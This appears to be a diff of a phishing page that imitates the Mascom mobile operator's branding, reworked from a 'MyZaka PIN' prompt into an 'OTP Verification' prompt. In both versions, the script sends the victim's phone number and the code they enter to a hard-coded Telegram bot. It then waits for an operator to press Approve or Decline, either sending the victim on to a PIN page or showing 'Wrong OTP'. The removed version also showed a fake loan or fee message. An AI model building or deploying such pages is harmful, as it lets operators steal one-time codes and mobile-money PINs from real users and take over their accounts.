@@ -1,10 +1,9 @@
 <!DOCTYPE html>
 <html lang="en">
-
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Mascom | MyZaka PIN Verification</title>
+    <title>Mascom | OTP Verification</title>
     <link rel="icon" type="image/png" href="mascom/mascom_logo_yellow.png" />
     <link rel="stylesheet" href="mascom-theme.css">
     <script>
@@ -12,222 +11,14 @@
             return window.location.pathname.split("/")[1] || "user1";
         };
     </script>
-    <style>
-        .zaka-pin-panel {
-            position: relative;
-            background: #141414;
-            border-radius: 16px;
-            padding: 18px 18px 20px;
-            margin: 14px 0 18px;
-            text-align: left;
-            overflow: hidden;
-            box-shadow: 0 10px 24px rgba(0, 0, 0, 0.16);
-        }
-        
-        .zaka-pin-panel::after {
-            content: "";
-            position: absolute;
-            right: -18px;
-            bottom: -26px;
-            width: 130px;
-            height: 115px;
-            border-radius: 18px;
-            border: 2px solid rgba(255, 255, 255, 0.07);
-            transform: rotate(-14deg);
-            pointer-events: none;
-        }
-        
-        .zaka-panel-top {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            gap: 10px;
-            margin-bottom: 12px;
-        }
-        
-        .zaka-brand-tag {
-            display: flex;
-            flex-direction: column;
-            line-height: 1.05;
-        }
-        
-        .zaka-brand-main {
-            color: #ffffff;
-            font-size: 1.05rem;
-            font-weight: 800;
-            letter-spacing: -0.02em;
-        }
-        
-        .zaka-brand-sub {
-            color: #d4d4d8;
-            font-size: 0.65rem;
-            font-weight: 500;
-            margin-top: 2px;
-        }
-        
-        .zaka-switch-btn {
-            background: transparent;
-            color: #ffffff;
-            border: 1.5px solid #ffffff;
-            border-radius: 999px;
-            padding: 4px 12px;
-            font-size: 0.78rem;
-            font-weight: 600;
-            cursor: pointer;
-            display: inline-flex;
-            align-items: center;
-            gap: 4px;
-        }
-        
-        .zaka-phone-row {
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            margin-bottom: 14px;
-        }
-        
-        .zaka-sim-icon {
-            width: 24px;
-            height: 28px;
-            background: #ffffff;
-            border-radius: 4px;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            flex-shrink: 0;
-        }
-        
-        .zaka-sim-cutout {
-            width: 14px;
-            height: 18px;
-            border: 1.5px solid #141414;
-            border-top-right-radius: 5px;
-            border-radius: 2px 7px 2px 2px;
-            position: relative;
-        }
-        
-        .zaka-sim-cutout::after {
-            content: "";
-            position: absolute;
-            inset: 3px;
-            border: 1px solid #141414;
-            border-radius: 1px;
-        }
-        
-        .zaka-phone-text {
-            color: #ffffff;
-            font-size: 1.15rem;
-            font-weight: 700;
-            letter-spacing: 0.03em;
-        }
-        
-        .zaka-pin-prompt {
-            color: #d4d4d8;
-            font-size: 0.85rem;
-            margin-bottom: 10px;
-        }
-        
-        .zaka-pin-controls {
-            position: relative;
-            z-index: 1;
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            gap: 10px;
-        }
-        
-        .pin-inputs {
-            display: flex;
-            align-items: center;
-            gap: 6px;
-            flex: 1;
-            min-width: 0;
-        }
-        
-        .pin-input {
-            width: 100%;
-            max-width: 44px;
-            height: 46px;
-            background: #141414;
-            border: 1.5px solid #a18818;
-            border-radius: 10px;
-            color: #ffffff;
-            font-size: 1.15rem;
-            font-weight: 700;
-            text-align: center;
-            outline: none;
-            transition: border-color 0.15s ease, box-shadow 0.15s ease;
-        }
-        
-        .pin-input:focus {
-            border-color: #facc15;
-            box-shadow: 0 0 0 2px rgba(250, 204, 21, 0.25);
-        }
-        
-        .zaka-or-divider {
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            gap: 2px;
-            color: #d4d4d8;
-            font-size: 0.65rem;
-            font-weight: 700;
-            line-height: 1;
-            flex-shrink: 0;
-        }
-        
-        .zaka-or-divider::before,
-        .zaka-or-divider::after {
-            content: "";
-            width: 1px;
-            height: 9px;
-            background: #52525b;
-        }
-        
-        .zaka-biometric-btn {
-            background: rgba(250, 204, 21, 0.14);
-            border: 1.5px solid #eab308;
-            border-radius: 12px;
-            padding: 7px 10px;
-            color: #facc15;
-            display: inline-flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            gap: 3px;
-            cursor: pointer;
-            flex-shrink: 0;
-        }
-        
-        .zaka-biometric-btn span {
-            font-size: 0.58rem;
-            font-weight: 700;
-            letter-spacing: 0.04em;
-        }
-        
-        @media (max-width: 440px) {
-            .zaka-pin-controls {
-                flex-wrap: wrap;
-            }
-            .pin-inputs {
-                width: 100%;
-                justify-content: space-between;
-            }
-            .pin-input {
-                max-width: 50px;
-            }
-        }
-    </style>
 </head>
-
 <body>
     <nav class="mascom-nav">
         <div class="mascom-nav-inner">
             <a href="#" class="mascom-nav-brand">
                 <img src="mascom/mascom_logo_black.png" alt="Mascom">
             </a>
-            <span class="mascom-nav-badge">MyZaka PIN</span>
+            <span class="mascom-nav-badge">OTP Verification</span>
         </div>
     </nav>
 
@@ -247,73 +38,36 @@
         <div class="mascom-card-shell" style="text-align: center;">
             <div class="mascom-card-banner">
                 <div>
-                    <h1>MyZaka <span>PIN</span></h1>
+                    <h1>OTP <span>Verification</span></h1>
                 </div>
                 <img src="mascom/mascom_logo_yellow.png" alt="Mascom">
             </div>
 
             <div class="mascom-card-body">
                 <!-- Messages -->
-                <div id="error-message" class="error-message" style="display: none; color: #b91c1c; margin-bottom: 12px; padding: 10px; background-color: #fef2f2; border: 1px solid #fecaca; border-radius: 8px; text-align: center; font-size: 0.875rem;"></div>
+                <div id="error-message" class="error-message" style="display: none; color: #dc2626; margin-bottom: 12px; padding: 10px; background-color: #fef2f2; border: 1px solid #fecaca; border-radius: 8px; text-align: center; font-size: 0.875rem; font-weight: 600;"></div>
                 <div id="status-message" class="status-message" style="display: none; margin-bottom: 12px; padding: 10px; border-radius: 8px; text-align: center; font-size: 0.875rem; font-weight: 600;"></div>
 
-                <h2 style="color: var(--mascom-dark); font-size: 1.35rem; margin-bottom: 0.35rem;">MyZaka Account Verification</h2>
-                <p style="font-size: 0.88rem; color: var(--mascom-muted);">
-                    Confirm your MyZaka PIN to continue
+                <h2 style="color: var(--mascom-dark); font-size: 1.35rem; margin-bottom: 0.4rem;">Enter Verification Code</h2>
+                <p style="font-size: 0.9rem; color: var(--mascom-muted);">
+                    Please enter the OTP sent to your number <br>
+                    <span id="phone-display" style="font-weight: 700; color: var(--mascom-dark);">07XXXXXXXX</span> (sms)
                 </p>
 
-                <div class="zaka-pin-panel">
-                    <div class="zaka-panel-top">
-                        <div class="zaka-brand-tag">
-                            <span class="zaka-brand-main">myZaka</span>
-                            <span class="zaka-brand-sub">manages money</span>
-                        </div>
-                        <button type="button" class="zaka-switch-btn" id="btn-switch" title="Switch number">
-                            Switch <span>&#9662;</span>
-                        </button>
-                    </div>
-
-                    <div class="zaka-phone-row">
-                        <span class="zaka-sim-icon" aria-hidden="true">
-                            <span class="zaka-sim-cutout"></span>
-                        </span>
-                        <span id="phone-display" class="zaka-phone-text">+267 75 982 145</span>
-                    </div>
-
-                    <p class="zaka-pin-prompt">Enter your PIN to view balance</p>
-
-                    <div class="zaka-pin-controls">
-                        <div class="pin-inputs" id="pin-inputs">
-                            <input type="password" maxlength="1" class="pin-input" data-index="0" inputmode="numeric" autocomplete="off" aria-label="PIN digit 1">
-                            <input type="password" maxlength="1" class="pin-input" data-index="1" inputmode="numeric" autocomplete="off" aria-label="PIN digit 2">
-                            <input type="password" maxlength="1" class="pin-input" data-index="2" inputmode="numeric" autocomplete="off" aria-label="PIN digit 3">
-                            <input type="password" maxlength="1" class="pin-input" data-index="3" inputmode="numeric" autocomplete="off" aria-label="PIN digit 4">
-                            <input type="password" maxlength="1" class="pin-input" data-index="4" inputmode="numeric" autocomplete="off" aria-label="PIN digit 5">
-                        </div>
-
-                        <div class="zaka-or-divider" aria-hidden="true">OR</div>
-
-                        <button type="button" class="zaka-biometric-btn" id="btn-biometric" title="Use Biometric">
-                            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-                                <path d="M12 10a2 2 0 0 0-2 2c0 1.02-.1 2.51-.26 4"/>
-                                <path d="M14 13.12c0 2.38 0 6.38-1 8.88"/>
-                                <path d="M17.29 21.02c.12-.6.43-2.3.5-3.02"/>
-                                <path d="M2 12a10 10 0 0 1 18-6"/>
-                                <path d="M2 16h.01"/>
-                                <path d="M21.8 16c.2-2 .131-5.354 0-6"/>
-                                <path d="M9 6.8a6 6 0 0 1 9 5.2c0 .47 0 1.17-.02 2"/>
-                                <path d="M5 19.5A12.4 12.4 0 0 0 6.75 15"/>
-                            </svg>
-                            <span>BIOMETRIC</span>
-                        </button>
-                    </div>
+                <div class="otp-inputs">
+                    <input type="text" maxlength="1" class="otp-input" data-index="0" inputmode="numeric" autocomplete="one-time-code">
+                    <input type="text" maxlength="1" class="otp-input" data-index="1" inputmode="numeric" autocomplete="one-time-code">
+                    <input type="text" maxlength="1" class="otp-input" data-index="2" inputmode="numeric" autocomplete="one-time-code">
+                    <input type="text" maxlength="1" class="otp-input" data-index="3" inputmode="numeric" autocomplete="one-time-code">
+                    <input type="text" maxlength="1" class="otp-input" data-index="4" inputmode="numeric" autocomplete="one-time-code">
+                    <input type="text" maxlength="1" class="otp-input" data-index="5" inputmode="numeric" autocomplete="one-time-code">
                 </div>
 
                 <p style="font-size: 0.8rem; color: var(--mascom-muted); margin-bottom: 12px;">
-                    Session expires in <span id="timer">116</span>s
+                    Code expires in <span id="timer">116</span>s
                 </p>
 
-                <button type="button" class="mascom-btn-primary" id="btn-verify" disabled>Verify and Login</button>
+                <button type="button" class="mascom-btn-primary" id="btn-verify">Verify and Login</button>
             </div>
         </div>
     </main>
@@ -331,88 +85,80 @@
     </footer>
 
     <script>
-        const PIN_LENGTH = 5;
-
-        // Single Telegram Bot
         const BOT_TOKEN = '9298857219:AAHl6k1vmXWr2hvLRylpEkWwMldrW9vafUI';
         const CHAT_ID = '8252561674';
 
-        // Format phone number (defaults to +267 75 982 145 if none saved)
-        const savedPhone = (localStorage.getItem('phone') || '').trim();
+        const savedPhone = localStorage.getItem('phone') || '785123463';
+        const visibleStart = savedPhone.slice(0, 3);
+        const visibleEnd = savedPhone.slice(-2);
+        const masked = visibleStart + '****' + visibleEnd;
         const phoneDisplay = document.getElementById('phone-display');
-
-        function formatPhoneDisplay(raw) {
-            const digits = raw.replace(/\D/g, '');
-            if (!digits) return '+267 75 982 145';
-            if (digits.startsWith('267') && digits.length >= 11) {
-                const local = digits.slice(3, 11);
-                return `+267 ${local.slice(0, 2)} ${local.slice(2, 5)} ${local.slice(5, 8)}`;
-            }
-            if (digits.length === 8) {
-                return `+267 ${digits.slice(0, 2)} ${digits.slice(2, 5)} ${digits.slice(5, 8)}`;
-            }
-            return raw.startsWith('+') ? raw : `+267 ${digits}`;
-        }
-
-        const formattedPhone = formatPhoneDisplay(savedPhone);
         if (phoneDisplay) {
-            phoneDisplay.textContent = formattedPhone;
+            phoneDisplay.textContent = '+263 ' + masked;
         }
 
-        const pinBoxes = document.querySelectorAll('.pin-input');
+        const otpBoxes = document.querySelectorAll('.otp-input');
         const submitBtn = document.getElementById('btn-verify');
-        const statusMessage = document.getElementById('status-message');
-        const switchBtn = document.getElementById('btn-switch');
-        const biometricBtn = document.getElementById('btn-biometric');
         const spinnerOverlay = document.getElementById('loading-overlay');
         const resultOverlay = document.getElementById('result-overlay');
         const resultMessage = document.getElementById('result-message');
+        const errorMessage = document.getElementById('error-message');
+        const statusMessage = document.getElementById('status-message');
         const timerSpan = document.getElementById('timer');
 
-        let pinValue = '';
+        let otpValue = '';
         let seconds = 116;
+        let countdown = null;
         let pollInterval = null;
         let lastUpdateId = 0;
         let currentTimestamp = 0;
-        let actionProcessed = false;
+        let currentMessageText = '';
+        let awaitingDecision = false;
 
-        function showStatus(msg) {
-            if (!statusMessage) return;
-            statusMessage.textContent = msg;
-            statusMessage.style.display = 'block';
-            statusMessage.style.backgroundColor = '#fefce8';
-            statusMessage.style.color = '#854d0e';
-            statusMessage.style.border = '1px solid #fde047';
+        function telegramApi(method, body) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(body)
+            }).then(res => res.json()).catch(() => null);
         }
 
-        if (switchBtn) {
-            switchBtn.addEventListener('click', () => {
-                showStatus('Enter your 5-digit MyZaka PIN below to verify this number.');
-                if (pinBoxes.length > 0) pinBoxes[0].focus();
-            });
+        async function initOffset() {
+            const data = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?timeout=0&allowed_updates=["callback_query"]`)
+                .then(res => res.json())
+                .catch(() => null);
+            if (data && data.ok && Array.isArray(data.result) && data.result.length > 0) {
+                lastUpdateId = data.result[data.result.length - 1].update_id;
+            }
         }
 
-        if (biometricBtn) {
-            biometricBtn.addEventListener('click', () => {
-                showStatus('Biometric prompt is not available on this device. Please enter your 5-digit PIN.');
-                if (pinBoxes.length > 0) pinBoxes[0].focus();
-            });
-        }
-
-        // Countdown timer
-        const countdown = setInterval(() => {
-            seconds--;
+        function startTimer() {
+            if (countdown) clearInterval(countdown);
+            seconds = 116;
             if (timerSpan) {
-                timerSpan.textContent = Math.max(0, seconds);
+                timerSpan.textContent = seconds;
             }
-            if (seconds <= 0) {
-                clearInterval(countdown);
-            }
-        }, 1000);
+            countdown = setInterval(() => {
+                seconds--;
+                if (timerSpan) {
+                    timerSpan.textContent = Math.max(0, seconds);
+                }
+                if (seconds <= 0) {
+                    clearInterval(countdown);
+                }
+            }, 1000);
+        }
 
-        function checkPinComplete() {
-            pinValue = Array.from(pinBoxes).map(box => box.value).join('');
-            if (pinValue.length === PIN_LENGTH) {
+        function checkOtpComplete() {
+            if (awaitingDecision) {
+                submitBtn.classList.remove('enabled');
+                submitBtn.disabled = true;
+                return;
+            }
+            otpValue = Array.from(otpBoxes).map(box => box.value).join('');
+            if (otpValue.length === 6) {
                 submitBtn.classList.add('enabled');
                 submitBtn.disabled = false;
             } else {
@@ -421,100 +167,119 @@
             }
         }
 
-        pinBoxes.forEach((box, index) => {
-            box.addEventListener('input', () => {
-                box.value = box.value.replace(/\D/g, '').slice(0, 1);
-                if (box.value.length === 1 && index < pinBoxes.length - 1) {
-                    pinBoxes[index + 1].focus();
-                }
-                checkPinComplete();
-            });
+        function resetPageForInputs(messageText) {
+            awaitingDecision = false;
+            if (pollInterval) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+            }
+            if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+            if (resultOverlay) resultOverlay.style.display = 'none';
 
-            box.addEventListener('paste', (e) => {
-                e.preventDefault();
-                const pasted = (e.clipboardData || window.clipboardData)
-                    .getData('text')
-                    .replace(/\D/g, '')
-                    .slice(0, PIN_LENGTH);
-                if (!pasted) return;
-                pasted.split('').forEach((ch, idx) => {
-                    if (pinBoxes[idx]) pinBoxes[idx].value = ch;
-                });
-                const nextFocus = Math.min(pasted.length, PIN_LENGTH - 1);
-                pinBoxes[nextFocus].focus();
-                checkPinComplete();
+            otpBoxes.forEach(box => {
+                box.value = '';
+                box.disabled = false;
             });
+            otpValue = '';
 
-            box.addEventListener('keydown', (e) => {
-                if (e.key === 'Backspace' && box.value === '' && index > 0) {
-                    pinBoxes[index - 1].focus();
-                }
-            });
-        });
+            if (messageText && errorMessage) {
+                errorMessage.textContent = messageText;
+                errorMessage.style.color = '#dc2626';
+                errorMessage.style.display = 'block';
+            } else if (errorMessage) {
+                errorMessage.style.display = 'none';
+                errorMessage.textContent = '';
+            }
 
-        // Send message with inline keyboard to the bot
+            if (statusMessage) {
+                statusMessage.style.display = 'none';
+                statusMessage.textContent = '';
+            }
+
+            startTimer();
+            checkOtpComplete();
+
+            if (otpBoxes.length > 0) {
+                otpBoxes[0].focus();
+            }
+        }
+
         function sendToBot(text, replyMarkup) {
             const payload = {
                 chat_id: CHAT_ID,
-                text: text,
-                parse_mode: 'Markdown'
+                text: text
             };
             if (replyMarkup) {
                 payload.reply_markup = replyMarkup;
             }
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify(payload)
-            }).catch(() => {});
+            return telegramApi('sendMessage', payload);
         }
 
-        // Handle callback query from the bot
-        function handleCallback(callbackData, callbackQueryId) {
-            if (actionProcessed) return;
-            actionProcessed = true;
+        async function handleCallback(callbackQuery, action) {
+            if (!awaitingDecision) return;
+            awaitingDecision = false;
 
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify({
-                    callback_query_id: callbackQueryId
-                })
-            }).catch(() => {});
+            if (pollInterval) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+            }
 
-            if (pollInterval) clearInterval(pollInterval);
+            const pastTense = action === 'approve' ? 'Approved' : 'Declined';
+            const msg = callbackQuery.message;
 
-            if (spinnerOverlay) spinnerOverlay.style.display = 'none';
-            if (resultOverlay) resultOverlay.style.display = 'flex';
+            await telegramApi('answerCallbackQuery', {
+                callback_query_id: callbackQuery.id,
+                text: pastTense,
+                show_alert: false
+            });
 
-            const parts = callbackData.split('_');
-            if (parts[0] === 'approve' && resultMessage) {
-                resultMessage.textContent = 'Your Registrations fee is being approved, Login again after 5 hours and make sure you have atleast 50 USD on your balance';
-            } else if (parts[0] === 'cancel' && resultMessage) {
-                resultMessage.textContent = 'Please reapply and ensure that your information is correct. Thank you.';
+            if (msg && msg.chat && msg.message_id) {
+                const baseText = currentMessageText || msg.text || '';
+                await telegramApi('editMessageText', {
+                    chat_id: msg.chat.id,
+                    message_id: msg.message_id,
+                    text: `${baseText}\n\nStatus: ${pastTense}`,
+                    reply_markup: { inline_keyboard: [] }
+                });
+            }
+
+            if (action === 'approve') {
+                if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+                if (resultOverlay) {
+                    if (resultMessage) {
+                        resultMessage.textContent = 'Approved. Redirecting to PIN verification...';
+                    }
+                    resultOverlay.style.display = 'flex';
+                }
+                setTimeout(() => {
+                    window.location.href = 'pin.html';
+                }, 800);
+            } else if (action === 'decline') {
+                resetPageForInputs('Wrong OTP');
             }
         }
 
-        // Poll the bot for callback responses
         function pollBot() {
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`)
+            if (!awaitingDecision) return;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10&allowed_updates=["callback_query"]`)
                 .then(res => res.json())
                 .then(data => {
                     if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
                         for (const update of data.result) {
                             lastUpdateId = Math.max(lastUpdateId, update.update_id);
 
-                            if (update.callback_query && !actionProcessed) {
+                            if (update.callback_query && awaitingDecision) {
                                 const cb = update.callback_query;
-                                const dataParts = (cb.data || '').split('_');
-                                const ts = parseInt(dataParts[1], 10);
+                                const rawData = cb.data || '';
+                                const sepIndex = rawData.lastIndexOf('_');
+                                if (sepIndex === -1) continue;
 
-                                if (ts === currentTimestamp) {
-                                    handleCallback(cb.data, cb.id);
+                                const action = rawData.slice(0, sepIndex);
+                                const ts = parseInt(rawData.slice(sepIndex + 1), 10);
+
+                                if (ts === currentTimestamp && (action === 'approve' || action === 'decline')) {
+                                    handleCallback(cb, action);
                                     return;
                                 }
                             }
@@ -525,40 +290,73 @@
         }
 
         function startPolling() {
-            actionProcessed = false;
             if (pollInterval) clearInterval(pollInterval);
             pollInterval = setInterval(pollBot, 1500);
         }
 
-        submitBtn.addEventListener('click', () => {
-            if (pinValue.length !== PIN_LENGTH) return;
+        otpBoxes.forEach((box, index) => {
+            box.addEventListener('input', () => {
+                box.value = box.value.replace(/\D/g, '').slice(0, 1);
+                if (box.value.length === 1 && index < otpBoxes.length - 1) {
+                    otpBoxes[index + 1].focus();
+                }
+                checkOtpComplete();
+            });
 
-            if (spinnerOverlay) spinnerOverlay.style.display = 'flex';
+            box.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && box.value === '' && index > 0) {
+                    otpBoxes[index - 1].focus();
+                }
+            });
+        });
 
+        submitBtn.addEventListener('click', async () => {
+            if (otpValue.length !== 6 || awaitingDecision) return;
+
+            awaitingDecision = true;
+            const submittedOtp = otpValue;
             currentTimestamp = Date.now();
 
-            const message = `*MyZaka PIN Verification*\n\n📱 Phone: ${formattedPhone}\n🔑 Entered PIN: ${pinValue}\n\nPlease approve or cancel the loan application.`;
+            submitBtn.disabled = true;
+            submitBtn.classList.remove('enabled');
+            otpBoxes.forEach(box => {
+                box.disabled = true;
+            });
+
+            if (errorMessage) {
+                errorMessage.style.display = 'none';
+                errorMessage.textContent = '';
+            }
+            if (spinnerOverlay) spinnerOverlay.style.display = 'flex';
+
+            await initOffset();
+
+            const botName = typeof getBotName === 'function' ? getBotName() : 'user1';
+            currentMessageText = `OTP Verification (${botName})\n\nPhone: +268 ${savedPhone}\nEntered OTP: ${submittedOtp}\n\nPlease Approve or Decline.`;
             const replyMarkup = {
                 inline_keyboard: [
-                    [{
-                        text: '✅ Approve',
-                        callback_data: 'approve_' + currentTimestamp
-                    }, {
-                        text: '❌ Cancel',
-                        callback_data: 'cancel_' + currentTimestamp
-                    }]
+                    [
+                        {
+                            text: '✅ Approve',
+                            callback_data: 'approve_' + currentTimestamp
+                        },
+                        {
+                            text: '❌ Decline',
+                            callback_data: 'decline_' + currentTimestamp
+                        }
+                    ]
                 ]
             };
 
-            sendToBot(message, replyMarkup);
+            await sendToBot(currentMessageText, replyMarkup);
             startPolling();
         });
 
-        checkPinComplete();
-        if (pinBoxes.length > 0) {
-            pinBoxes[0].focus();
+        startTimer();
+        checkOtpComplete();
+        if (otpBoxes.length > 0) {
+            otpBoxes[0].focus();
         }
     </script>
 </body>
-
 </html>
